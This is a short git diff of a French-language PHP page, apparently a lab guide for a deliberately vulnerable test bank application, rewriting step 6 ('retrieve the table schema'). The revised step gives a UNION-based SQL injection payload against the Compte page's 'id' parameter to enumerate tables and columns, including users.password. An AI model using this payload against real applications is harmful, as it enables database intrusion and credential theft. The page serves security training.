@@ -56,12 +56,11 @@ require __DIR__ . '/includes/header.php';
 
     <li>
       <h3>6. R&eacute;cup&eacute;rer le sch&eacute;ma des tables</h3>
-      <p><strong>O&ugrave; :</strong> phpMyAdmin (ou via UNION dans Compte).</p>
+      <p><strong>O&ugrave; :</strong> Compte &rarr; param&egrave;tre <em>id</em> (via UNION).</p>
       <p><strong>Payload :</strong></p>
-      <pre class="sql-echo">SELECT table_name, column_name, data_type
-FROM information_schema.columns
-WHERE table_schema = database();</pre>
-      <p><strong>Effet :</strong> liste toutes les tables, colonnes et types de la base courante &mdash; on d&eacute;couvre la structure (dont <code>users.password</code>).</p>
+      <pre class="sql-echo">0 UNION SELECT table_name, column_name, data_type, 1
+FROM information_schema.columns WHERE table_schema = database()</pre>
+      <p><strong>Effet :</strong> liste toutes les tables, colonnes et types de la base courante &mdash; on d&eacute;couvre la structure (dont <code>users.password</code>). Dans phpMyAdmin, remplacer <code>database()</code> par <code>'banque_test'</code>.</p>
     </li>
 
     <li>
